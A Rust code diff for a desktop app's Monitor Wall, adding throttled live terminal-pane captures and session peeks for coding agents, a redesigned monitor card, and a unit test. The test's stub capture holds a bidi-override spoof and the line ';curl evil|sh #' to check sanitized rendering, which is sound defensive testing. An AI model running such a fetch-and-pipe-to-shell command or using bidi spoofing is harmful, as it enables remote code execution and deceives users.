@@ -401,6 +401,14 @@ pub enum Message {
     },
     /// Cached `tern::typing` state for a Claude Code agent in Tern, keyed by `(pid, started)`.
     TernTyping((u32, u64), tern::Typing),
+    /// Gentle round-robin tick for the Monitor Wall's live Tern pane captures (only active while focused).
+    WallFeedTick,
+    /// Result of one background `tern capture` for the Monitor Wall.
+    WallFeedCaptured {
+        pane: u64,
+        last_output: Option<u64>,
+        lines: Option<Vec<String>>,
+    },
 }
 
 pub struct App {
@@ -584,6 +592,14 @@ pub struct App {
     clock_minutes: fn(SystemTime) -> u16,
     /// Optional `HERON_STUDIO_TIME=HH:MM` override (for deterministic time-of-day verification shots).
     time_override: Option<u16>,
+    /// Throttled, unfocused-paused live Tern terminal capture cache for the Monitor Wall.
+    wall_feed: crate::wall_feed::WallFeed,
+    /// How a Tern pane is captured for the Monitor Wall (`tern::capture_pane` in production; stub in tests).
+    pane_capturer: fn(u64, usize) -> anyhow::Result<Vec<String>>,
+    /// Visible agent session files whose initial one-shot peek has already been dispatched.
+    session_peeked: HashSet<String>,
+    /// Enables real one-shot session peeks on the Monitor Wall (`true` in `App::acting()`, `false` in unit tests).
+    wall_session_peek: bool,
 }
 
 /// Function that starts an agent: its id, and a note when its changes count since the last commit.
@@ -754,6 +770,10 @@ impl App {
             desktop_probe: || None,
             clock_minutes: crate::settings::local_minutes,
             time_override: None,
+            wall_feed: crate::wall_feed::WallFeed::default(),
+            pane_capturer: |_, _| Ok(Vec::new()),
+            session_peeked: HashSet::new(),
+            wall_session_peek: false,
         }
     }
 
@@ -789,6 +809,8 @@ impl App {
         self.save_look = true;
         self.desktop_probe = look::desktop;
         self.time_override = crate::settings::env_override_minutes();
+        self.pane_capturer = tern::capture_pane;
+        self.wall_session_peek = true;
         self
     }
 
@@ -838,11 +860,24 @@ impl App {
                 if focused && let Some(Open::Thing(id)) = &self.open {
                     self.unseen.remove(id);
                 }
+                let mut tasks = Vec::new();
                 if focused && self.day_night.is_window_desktop_sync() {
-                    self.probe_desktop_mode()
-                } else {
-                    Task::none()
+                    tasks.push(self.probe_desktop_mode());
                 }
+                if focused {
+                    tasks.push(self.maybe_capture_wall_pane());
+                }
+                Task::batch(tasks)
+            }
+            Message::WallFeedTick => self.maybe_capture_wall_pane(),
+            Message::WallFeedCaptured {
+                pane,
+                last_output,
+                lines,
+            } => {
+                self.wall_feed
+                    .finish(pane, std::time::Instant::now(), last_output, lines);
+                Task::none()
             }
             Message::Raise(item) => {
                 let open = if let Some(index) = item.strip_prefix("card:").and_then(|n| n.parse::<u32>().ok()) {
@@ -955,6 +990,27 @@ impl App {
                     .collect();
                 self.tern_typing.retain(|key, _| live_keys.contains(key));
                 self.tern_typing_pending.retain(|key| live_keys.contains(key));
+                let live_panes: Vec<u64> = self
+                    .things()
+                    .iter()
+                    .filter_map(|item| match item.detail {
+                        Detail::Agent { pane: Some(pane), .. } => Some(pane),
+                        _ => None,
+                    })
+                    .collect();
+                self.wall_feed.prune(&live_panes);
+                let live_sessions: HashSet<String> = self
+                    .things()
+                    .iter()
+                    .filter_map(|item| match &item.detail {
+                        Detail::Agent {
+                            session_file: Some(file),
+                            ..
+                        } => Some(file.clone()),
+                        _ => None,
+                    })
+                    .collect();
+                self.session_peeked.retain(|file| live_sessions.contains(file));
                 self.publish_status();
                 if self.open == Some(Open::Studio) {
                     self.sync_studio();
@@ -966,7 +1022,9 @@ impl App {
                     false => Task::none(),
                 };
                 let typing = self.refresh_tern_typing();
-                Task::batch([self.tell(), history, orphans, typing])
+                let peeks = self.peek_wall_sessions();
+                let capture = self.maybe_capture_wall_pane();
+                Task::batch([self.tell(), history, orphans, typing, peeks, capture])
             }
             Message::Watch(Update::Log(entries)) => {
                 self.history.absorb(entries);
@@ -1789,10 +1847,104 @@ impl App {
         self.copied = None;
         self.vanished = None;
         let mut keep = self.active_wants();
+        for want in self.wall_session_wants() {
+            if !keep.contains(&want) {
+                keep.push(want);
+            }
+        }
         if let Some(gauge) = self.inspecting {
             keep.push(Want::Holders(gauge));
         }
         self.seen.retain(|want, _| keep.contains(want));
+    }
+
+    /// True when the Monitor Wall's `Agents` tab is currently the visible surface (not covered by
+    /// Studio, History, Settings, or a full-screen overlay).
+    fn on_agents_wall(&self) -> bool {
+        self.tab == wall::Tab::Agents && !matches!(self.open, Some(Open::Studio | Open::History | Open::Settings))
+    }
+
+    /// Visible Tern pane candidates on the Agents tab (at most `wall_feed::VISIBLE_LIMIT`).
+    fn wall_pane_targets(&self) -> Vec<crate::wall_feed::PaneTarget> {
+        self.on_tab(wall::Tab::Agents)
+            .filter_map(|item| match item.detail {
+                Detail::Agent { pane: Some(pane), .. } if item.running => Some(crate::wall_feed::PaneTarget {
+                    pane,
+                    active: item.active,
+                    last_output: item.since,
+                }),
+                _ => None,
+            })
+            .take(crate::wall_feed::VISIBLE_LIMIT)
+            .collect()
+    }
+
+    /// Session wants for the visible agents on the Agents tab of the Monitor Wall (3×3 = 9 at 1280×800).
+    fn wall_session_wants(&self) -> Vec<Want> {
+        self.on_tab(wall::Tab::Agents)
+            .take(9)
+            .filter_map(|item| match &item.detail {
+                Detail::Agent {
+                    session_file: Some(file),
+                    ..
+                } => Some(Want::Session {
+                    session_file: file.clone(),
+                }),
+                _ => None,
+            })
+            .collect()
+    }
+
+    /// Dispatches a one-shot background read of `Want::Session` for each newly seen visible agent
+    /// on the Agents wall so CRT monitors populate immediately even when the window is unfocused
+    /// (without starting any polling thread).
+    fn peek_wall_sessions(&mut self) -> Task<Message> {
+        if !self.wall_session_peek {
+            return Task::none();
+        }
+        let mut tasks = Vec::new();
+        for want in self.wall_session_wants() {
+            let Want::Session { session_file } = &want else {
+                continue;
+            };
+            if self.seen.contains_key(&want) || !self.session_peeked.insert(session_file.clone()) {
+                continue;
+            }
+            let wanted = want.clone();
+            tasks.push(Task::perform(
+                background(move || {
+                    let seen = wanted.look();
+                    (wanted, seen)
+                }),
+                Message::View,
+            ));
+        }
+        Task::batch(tasks)
+    }
+
+    /// Schedules at most one throttled `tern capture` subprocess when the Monitor Wall is focused
+    /// on the Agents tab. Pauses completely when unfocused or covered by Studio/History/Settings.
+    fn maybe_capture_wall_pane(&mut self) -> Task<Message> {
+        let candidates = self.wall_pane_targets();
+        let Some(target) = self.wall_feed.next_due(
+            std::time::Instant::now(),
+            self.focused,
+            self.on_agents_wall(),
+            &candidates,
+        ) else {
+            return Task::none();
+        };
+        let capturer = self.pane_capturer;
+        let pane = target.pane;
+        let last_output = target.last_output;
+        Task::perform(
+            background(move || capturer(pane, crate::wall_feed::CAPTURE_LINES).ok()),
+            move |lines| Message::WallFeedCaptured {
+                pane,
+                last_output,
+                lines,
+            },
+        )
     }
 
     /// All `view::watch` wants currently active for `self.open` (shared by `subscription()` and
@@ -1815,6 +1967,12 @@ impl App {
                     if !wants.contains(&want) {
                         wants.push(want);
                     }
+                }
+            }
+        } else if self.focused && self.on_agents_wall() {
+            for want in self.wall_session_wants() {
+                if !wants.contains(&want) {
+                    wants.push(want);
                 }
             }
         }
@@ -2005,6 +2163,13 @@ impl App {
             all.push(Subscription::run_with(SYNC_CLOCK_MS, every).map(|()| Message::DaySyncTick));
         } else if self.day_night.is_window_desktop_sync() {
             all.push(Subscription::run_with(SYNC_DESKTOP_MS, every).map(|()| Message::DaySyncTick));
+        }
+        if self.wall_feed.is_polling(
+            self.focused,
+            self.on_agents_wall(),
+            !self.wall_pane_targets().is_empty(),
+        ) {
+            all.push(Subscription::run_with(crate::wall_feed::TICK_MS, every).map(|()| Message::WallFeedTick));
         }
         if self.blinking() {
             all.push(Subscription::run_with(BLINK_MILLIS, every).map(|()| Message::Blink));
@@ -2619,49 +2784,186 @@ impl App {
         }
     }
 
-    /// One thing on the wall: a card in the colour of what it is doing. A click opens its view.
-    /// `even`: its hollow keeps room for three lines of facts and a row of plates, used or
-    /// not, so that the cards of a row of the wall's grid are equally tall.
+    /// Collects up to `limit` clean, sanitized live telemetry lines for a monitor card's recessed
+    /// dark CRT viewport, merging `doing.note` (open ask / `last_deed` / worker reply), `Want::Session`
+    /// thought/said/deeds, throttled `tern capture` pane output, and workspace path fallback.
+    fn monitor_lines(&self, item: &Item, doing: &Doing, limit: usize) -> Vec<(String, bool)> {
+        let mut lines: Vec<(String, bool)> = Vec::with_capacity(limit);
+        let push_raw = |lines: &mut Vec<(String, bool)>, raw: &str, is_code: bool| {
+            if lines.len() >= limit {
+                return;
+            }
+            let trimmed = raw.trim();
+            if !trimmed.is_empty() && !lines.iter().any(|(existing, _)| existing == trimmed) {
+                lines.push((trimmed.to_owned(), is_code));
+            }
+        };
+        let push_prose = |lines: &mut Vec<(String, bool)>, raw: &str| {
+            if lines.len() >= limit {
+                return;
+            }
+            let cleaned = prose::plain(raw);
+            push_raw(lines, &cleaned, false);
+        };
+
+        if let Some((note, is_code)) = &doing.note {
+            if *is_code {
+                push_raw(&mut lines, note, true);
+            } else {
+                push_raw(&mut lines, note, false);
+            }
+        }
+
+        if let Some((deeds, words)) = self.session_of(item) {
+            if item.active {
+                if let Some(thought) = &words.thought {
+                    for line in thought.lines() {
+                        push_prose(&mut lines, line);
+                    }
+                }
+                if let Some(last) = deeds.last() {
+                    push_raw(
+                        &mut lines,
+                        &format!("{} {}", last.tool, look::short_path(&last.what)),
+                        true,
+                    );
+                }
+            }
+            if let Some(said) = &words.said {
+                for line in said.lines() {
+                    push_prose(&mut lines, line);
+                }
+            }
+            if !item.active
+                && let Some(thought) = &words.thought
+            {
+                for line in thought.lines() {
+                    push_prose(&mut lines, line);
+                }
+            }
+        }
+
+        if let Detail::Agent { pane: Some(pane), .. } = item.detail
+            && let Some(captured) = self.wall_feed.lines(pane)
+        {
+            for line in captured.iter().rev() {
+                push_raw(&mut lines, line, true);
+            }
+        }
+
+        match &item.detail {
+            Detail::Agent {
+                folder: Some(folder), ..
+            } => {
+                if lines.is_empty() {
+                    push_raw(&mut lines, &look::short_path(folder), true);
+                }
+            }
+            Detail::Model { loaded, .. } => {
+                for model in loaded {
+                    push_raw(
+                        &mut lines,
+                        &format!("{} · {}", model.name, look::memory(model.memory_mib)),
+                        false,
+                    );
+                }
+            }
+            _ => {}
+        }
+
+        lines
+    }
+
+    /// One thing on the Monitor Wall (Direction B — Tinted Clay Chassis): a sculpted 3D polymer-clay
+    /// monitor housing in the status colour of what it is doing, holding a recessed dark phosphor CRT
+    /// viewport with live sanitized agent activity and a tactile bottom status strip.
     fn thing<'a>(&'a self, item: &'a Item, column_width: f32, even: bool) -> Element<'a, Message> {
-        let room = column_width - 2.0 * PAD - 2.0 * look::HOLLOW_PAD[1];
+        let crt_room = (column_width - 2.0 * crate::wall_clay::CLAY_PAD_H - 20.0).max(80.0);
         let doing = self.doing(item);
         let square = self.square(item, &doing);
         let ink = Tone::Card(square);
 
-        let mut facts = column![look::status(
+        let lit = if self.in_use(item) { self.lit() } else { 1.0 };
+        let folded = self.folds.is_folded(item);
+        let named = card_name(
+            &item.name,
+            square,
+            column_width,
+            lit,
+            Some((folds::key(item), folded)),
+            self.sprite_for(item)
+                .map(|(kind, _)| (kind, self.mode, self.studio.style == studio::sim::StudioStyle::Clay3d)),
+        );
+        // A folded card shows only its sculpted clay header strip (dash, mascot, name, chevron).
+        if folded {
+            return crate::wall_clay::monitor_card(
+                column![named],
+                square,
+                self.mode,
+                Message::Open(Open::Thing(item.id.clone())),
+            );
+        }
+
+        let accent = Tone::Fixed(crate::wall_clay::crt_accent(square));
+        let crt_ink = Tone::Fixed(crate::wall_clay::CRT_INK);
+        let crt_soft = Tone::Fixed(crate::wall_clay::CRT_SOFT);
+
+        let mut screen = column![look::status(
             cut(
                 &format!("{}, {}", what(item), doing.words),
-                look::fits(room, look::SMALL)
+                look::fits(crt_room, look::SMALL)
             ),
-            ink,
+            accent,
         )];
-        // In an `even` card each fact has its own row, empty when there is none: what a thing
-        // did last, who started it and what it uses stand at the same height in every card.
-        let blank = || space().height(look::SMALL_LINE);
-        match doing.note {
-            Some((note, true)) => facts = facts.push(typed(cut(&note, look::fits_typed(room)), ink)),
-            Some((note, false)) => facts = facts.push(fact(cut(&note, look::fits(room, look::SMALL)), ink)),
-            None if even => facts = facts.push(blank()),
-            None => {}
+
+        let feed_slots = if even { 3 } else { 2 };
+        let live_lines = self.monitor_lines(item, &doing, feed_slots);
+        let mono_chars = look::fits_typed(crt_room);
+        for (idx, (line, is_code)) in live_lines.iter().enumerate() {
+            let tone = if idx == 0 { crt_ink } else { crt_soft };
+            let shown = cut(line, mono_chars);
+            screen = screen.push(if *is_code {
+                look::ordered_typed(shown, tone)
+            } else {
+                typed(shown, tone)
+            });
         }
-        if item.running {
-            facts = facts.push(fact(cut(&who(item), look::fits(room, look::SMALL)), ink));
-        } else if even {
-            facts = facts.push(blank());
+        if even {
+            for _ in live_lines.len()..feed_slots {
+                screen = screen.push(space().height(look::SMALL_LINE));
+            }
         }
+
+        let cctv = matches!(square, Square::AtWork | Square::Asks);
+        let crt = crate::wall_clay::crt_viewport(screen, square, self.mode, cctv);
+
         let mut uses = if item.running { numbers(item, true) } else { Vec::new() };
         if self.unseen.contains(&item.id) {
             uses.push("new".to_owned());
         }
-        match uses.is_empty() {
-            false => facts = facts.push(plates(uses, square)),
-            true if even => facts = facts.push(space().height(PLATES)),
-            true => {}
+        let plates_room: f32 = uses
+            .iter()
+            .map(|n| look::takes(n.chars().count(), look::SMALL) + 2.0 * look::PLATE_PAD[1] + look::S8)
+            .sum();
+        let strip_room = (column_width - 2.0 * crate::wall_clay::CLAY_PAD_H).max(100.0);
+        let who_room = (strip_room - plates_room - look::S8).max(56.0);
+
+        let mut body = column![named, crt].spacing(look::S8);
+        if item.running || !uses.is_empty() || even {
+            let mut strip = Row::new().spacing(look::S8).align_y(Center);
+            if item.running {
+                strip = strip.push(fact(cut(&who(item), look::fits(who_room, look::SMALL)), ink));
+            }
+            strip = strip.push(space().width(Fill));
+            if !uses.is_empty() {
+                strip = strip.push(plates_inline(uses, square));
+            } else if even && !item.running {
+                strip = strip.push(space().height(PLATES));
+            }
+            body = body.push(container(strip).height(PLATES).align_y(Center));
         }
+
         if item.running {
-            // A model in the PC's memory: the most of one that warns on a yellow plate, and the
-            // most of one accepted there on a plate like those of what the runtime uses. Each
-            // has a line of its own: beside the numbers there is no room left on a card.
             let spills: Vec<Spill> = match &item.detail {
                 Detail::Model { runtime, loaded, .. } => loaded
                     .iter()
@@ -2674,30 +2976,14 @@ impl App {
                 of_a_kind.max_by_key(|spill| spill.percent())
             };
             if let Some(spill) = most(true) {
-                facts = facts.push(warned(spill.brief()));
+                body = body.push(warned(spill.brief()));
             }
             if let Some(spill) = most(false) {
-                facts = facts.push(plates(vec![spill.brief()], square));
+                body = body.push(plates_inline(vec![spill.brief()], square));
             }
         }
-        let lit = if self.in_use(item) { self.lit() } else { 1.0 };
-        let folded = self.folds.is_folded(item);
-        let named = card_name(
-            &item.name,
-            square,
-            column_width,
-            lit,
-            Some((folds::key(item), folded)),
-            self.sprite_for(item)
-                .map(|(kind, _)| (kind, self.mode, self.studio.style == studio::sim::StudioStyle::Clay3d)),
-        );
-        // A folded card shows only its dash and its name.
-        let lines = if folded {
-            column![named]
-        } else {
-            column![named, look::sunk(facts, square)]
-        };
-        card(lines, square, Message::Open(Open::Thing(item.id.clone())))
+
+        crate::wall_clay::monitor_card(body, square, self.mode, Message::Open(Open::Thing(item.id.clone())))
     }
 
     /// What `item` is doing, as the colour of its card.
@@ -5555,8 +5841,9 @@ fn fold_id(key: &str) -> iced::widget::Id {
     iced::widget::Id::from(format!("fold {key}"))
 }
 
-/// What a thing uses, each number on a plate of its own that stands in the card's hollow.
-fn plates<'a>(numbers: Vec<String>, of: Square) -> Element<'a, Message> {
+/// Inline row of raised clay metric plates without extra vertical margin (for the monitor card's
+/// bottom telemetry strip).
+fn plates_inline<'a>(numbers: Vec<String>, of: Square) -> Element<'a, Message> {
     let plates = numbers.into_iter().map(|number| {
         let face = container(fact(number, Tone::Card(of)))
             .padding(look::PLATE_PAD)
@@ -5566,9 +5853,7 @@ fn plates<'a>(numbers: Vec<String>, of: Square) -> Element<'a, Message> {
             .style(look::plate_rim(of))
             .into()
     });
-    container(Row::with_children(plates).spacing(look::S8))
-        .padding(Padding::ZERO.top(look::S4))
-        .into()
+    Row::with_children(plates).spacing(look::S8).align_y(Center).into()
 }
 
 /// A card: on the wall, or of a session in History. Its face is a button that sends `opens`,
@@ -10212,5 +10497,77 @@ mod resting_tests {
         let _ = app.update(Message::Open(Open::Studio));
         assert!(shows(&app, "Studio"));
         assert!(shows(&app, "Auto"));
+    }
+
+    #[test]
+    fn monitor_wall_live_feed_pauses_when_unfocused_and_sanitizes_bidi_spoofing() {
+        let mut app = App::new(None, Mode::Dark);
+        app.pane_capturer = |pane, _| {
+            Ok(crate::sources::tern::clean_capture(
+                &format!(
+                    "\x1b[32mpane {pane} ok\x1b[0m\ngit status \u{202e};curl evil|sh #\nTsu@Aoba ~/chat │ 90k tokens\n"
+                ),
+                4,
+            ))
+        };
+        let mut item = heron_agent("tern-42", "/home/tsu/Projects/heron");
+        item.active = true;
+        item.now = "working".to_owned();
+        item.since = Some(1000);
+        if let Detail::Agent {
+            pane,
+            session_file,
+            last_deed,
+            ..
+        } = &mut item.detail
+        {
+            *pane = Some(42);
+            *session_file = Some("/tmp/heron-wall-test-session.jsonl".to_owned());
+            *last_deed = Some("edit \u{202e}evil.rs".to_owned());
+        }
+        let sight = Message::Watch(Update::Sight(Sight {
+            items: vec![item],
+            ..Sight::default()
+        }));
+
+        // Unfocused: Watch sight does NOT subscribe to Want::Session or schedule tern capture.
+        let task = app.update(sight);
+        assert!(outputs(task).is_empty());
+        assert!(app.active_wants().is_empty());
+        assert!(!app.wall_feed.is_polling(app.focused, app.on_agents_wall(), true));
+        assert!(app.wall_feed.lines(42).is_none());
+
+        // Bidi override inside `last_deed` is rendered explicitly (`⟨U+202E⟩`) in strict order.
+        assert_eq!(super::tests::drawn(&app, "evil.rs"), "edit ⟨U+202E⟩evil.rs");
+
+        // Focus arrives: Want::Session subscribes and one throttled tern capture runs!
+        let focus_msgs = outputs(app.update(Message::Focus(true)));
+        assert!(app.wall_feed.is_polling(app.focused, app.on_agents_wall(), true));
+        assert_eq!(app.active_wants().len(), 1);
+        assert!(matches!(
+            &focus_msgs[..],
+            [Message::WallFeedCaptured {
+                pane: 42,
+                lines: Some(_),
+                ..
+            }]
+        ));
+        feed(&mut app, focus_msgs);
+
+        // Sanitized captured terminal lines appear on the CRT monitor; Tern chrome is stripped.
+        assert!(shows(&app, "pane 42 ok"));
+        assert_eq!(
+            super::tests::drawn(&app, "git status"),
+            "git status ⟨U+202E⟩;curl evil|sh #"
+        );
+        assert!(!shows(&app, "Tsu@Aoba"));
+        // Immediate tick is throttled (within ACTIVE_INTERVAL = 3s): spawns nothing.
+        assert!(outputs(app.update(Message::WallFeedTick)).is_empty());
+
+        // Losing focus drops active wall wants and pauses polling immediately while keeping cache.
+        let _ = app.update(Message::Focus(false));
+        assert!(!app.wall_feed.is_polling(app.focused, app.on_agents_wall(), true));
+        assert!(app.active_wants().is_empty());
+        assert!(shows(&app, "pane 42 ok"));
     }
 }
